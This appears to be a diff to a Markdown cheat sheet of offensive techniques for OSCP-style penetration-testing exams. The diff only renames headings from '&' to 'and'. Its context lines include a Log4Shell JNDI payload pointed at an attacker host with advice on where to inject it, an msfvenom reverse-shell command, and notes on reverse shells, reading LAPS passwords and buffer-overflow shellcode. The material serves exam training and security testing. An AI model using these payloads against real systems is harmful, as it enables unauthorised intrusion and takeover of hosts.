@@ -13,14 +13,14 @@ A searchable reference of the offensive techniques that recur across the OSCP / 
 - [Recon](#recon) (3)
 - [Enumeration](#enumeration) (29)
 - [Web Exploitation](#web-exploitation) (18)
-- [Finding & Modifying Exploits](#finding--modifying-exploits) (5)
-- [Access & Shells](#access--shells) (9)
+- [Finding and Modifying Exploits](#finding-and-modifying-exploits) (5)
+- [Access and Shells](#access-and-shells) (9)
 - [File Transfers](#file-transfers) (6)
 - [Password Attacks](#password-attacks) (6)
 - [Linux Privesc](#linux-privesc) (13)
 - [Windows Privesc](#windows-privesc) (11)
 - [Active Directory](#active-directory) (20)
-- [Pivoting & Tunneling](#pivoting--tunneling) (8)
+- [Pivoting and Tunneling](#pivoting-and-tunneling) (8)
 
 
 ## Recon
@@ -751,7 +751,7 @@ ${jndi:ldap://10.10.14.x:1389/a}
 **Why:** If a Java app logs attacker-controlled input, this string turns a log line into code execution. Try it in User-Agent, X-Forwarded-For and any form field; watch your JNDI server for the hit.
 
 
-## Finding & Modifying Exploits
+## Finding and Modifying Exploits
 
 ### Search for a public exploit
 `tags:` searchsploit, exploit-db, cve, exploits
@@ -841,7 +841,7 @@ msfvenom -p windows/shell_reverse_tcp LHOST=10.10.14.x LPORT=443 -b "\x00" -f py
 **Gotcha:** Identify ALL bad chars before choosing the JMP ESP address and generating shellcode - one missed bad char mangles your return address or payload and the exploit silently fails.
 
 
-## Access & Shells
+## Access and Shells
 
 ### Reverse shell one-liners (Linux)
 `tags:` reverse-shell, bash, nc, python, shell, revshell
@@ -1855,7 +1855,7 @@ pyLAPS.py --action get -d box.htb -u user -p pass --dc $IP
 **Why:** If your account (or a group it's in) can read LAPS, you get local administrator on every machine it covers - a fast lateral sweep across the domain.
 
 
-## Pivoting & Tunneling
+## Pivoting and Tunneling
 
 ### SSH port forwarding (L / R / D)
 `tags:` ssh, port-forward, pivoting, tunnel, proxychains
